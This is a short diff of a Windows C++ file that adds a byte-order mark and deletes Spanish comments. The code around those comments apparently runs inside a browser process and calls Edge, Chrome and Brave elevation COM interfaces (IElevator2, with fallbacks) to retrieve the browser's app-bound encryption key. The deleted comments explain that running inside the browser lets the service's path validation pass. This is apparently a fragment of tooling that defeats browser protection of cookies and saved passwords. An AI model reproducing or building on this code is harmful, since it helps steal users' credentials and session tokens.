@@ -1,4 +1,4 @@
-#include <windows.h>
+﻿#include <windows.h>
 #include <objbase.h>
 #include <oleauto.h>
 #include <cstdint>
@@ -257,9 +257,9 @@ static DWORD RunAbImpl(RemoteArg* a) {
     WriteMark(a->markFile, 'C');
     long hr1 = 0, hr2 = 0;
     unsigned long er1 = 0, er2 = 0;
-    // Dentro del proceso del navegador la validacion de ruta pasa: probar Edge
-    // con su vtable primero (asi Edge no depende de Brave instalado), y luego
-    // Chrome/Brave con IElevator2 + fallback.
+
+
+
     if (TryClsidEdge(blob, edge, kEdgeV2, key, hr1, er1)) ok = true;
     else if (TryClsidEdge(blob, edge, kEdge, key, hr1, er1)) ok = true;
     else if (a->braveFirst) {
